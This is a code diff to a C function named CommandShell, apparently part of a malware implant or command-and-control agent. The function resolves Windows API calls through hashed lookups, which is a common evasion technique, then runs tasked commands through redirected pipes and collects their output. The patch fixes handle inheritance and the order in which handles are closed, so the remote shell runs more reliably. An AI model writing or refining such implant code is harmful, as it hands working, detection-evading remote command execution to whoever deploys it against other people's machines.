@@ -69,6 +69,7 @@ UINT32 DetectEndianness(PVOID Buffer, UINT32 Size){
 
 VOID CommandShell(PTASK_PARSER Parser){
     typedef BOOL (WINAPI* fn_CreatePipe)(PHANDLE, PHANDLE, LPSECURITY_ATTRIBUTES, DWORD);
+    typedef BOOL (WINAPI* fn_SetHandleInformation)(HANDLE, DWORD, DWORD);
     typedef BOOL (WINAPI* fn_CreateProcessA)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
     typedef BOOL (WINAPI* fn_ReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
     typedef BOOL (WINAPI* fn_Close)(HANDLE);
@@ -81,6 +82,7 @@ VOID CommandShell(PTASK_PARSER Parser){
     if (!k32) return;
 
     fn_CreatePipe     pPipe    = (fn_CreatePipe)ResolveFuncH(k32, H_CreatePipe);
+    fn_SetHandleInformation pSetInherit = (fn_SetHandleInformation)ResolveFuncH(k32, H_SetHandleInformation);
     fn_CreateProcessA pExec    = (fn_CreateProcessA)ResolveFuncH(k32, H_CreateProcessA);
     fn_ReadFile       pRead    = (fn_ReadFile)ResolveFuncH(k32, H_ReadFile);
     fn_Close          pClose   = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
@@ -89,7 +91,7 @@ VOID CommandShell(PTASK_PARSER Parser){
     fn_ReAlloc        pReAlloc = (fn_ReAlloc)ResolveFuncH(k32, H_LocalReAlloc);
     fn_Free           pFree    = (fn_Free)ResolveFuncH(k32, H_LocalFree);
 
-    if (!pPipe || !pExec || !pRead || !pClose || !pWait || !pAlloc)
+    if (!pPipe || !pSetInherit || !pExec || !pRead || !pClose || !pWait || !pAlloc)
         return;
 
     UINT32  dwLen           = 0;
@@ -120,6 +122,9 @@ VOID CommandShell(PTASK_PARSER Parser){
         return;
     }
 
+    pSetInherit(hStdInWr, HANDLE_FLAG_INHERIT, 0);
+    pSetInherit(hStdOutRd, HANDLE_FLAG_INHERIT, 0);
+
     si.cb         = sizeof(STARTUPINFOA);
     si.dwFlags    = STARTF_USESTDHANDLES;
     si.hStdError  = hStdOutWr;
@@ -132,6 +137,7 @@ VOID CommandShell(PTASK_PARSER Parser){
         return;
     }
 
+    pClose(hStdInWr);
     pClose(hStdOutWr);
     pClose(hStdInRd);
 
@@ -154,7 +160,6 @@ VOID CommandShell(PTASK_PARSER Parser){
 
     pFree(pOut);
     pClose(hStdOutRd);
-    pClose(hStdInWr);
     pClose(pi.hProcess);
     pClose(pi.hThread);
 }
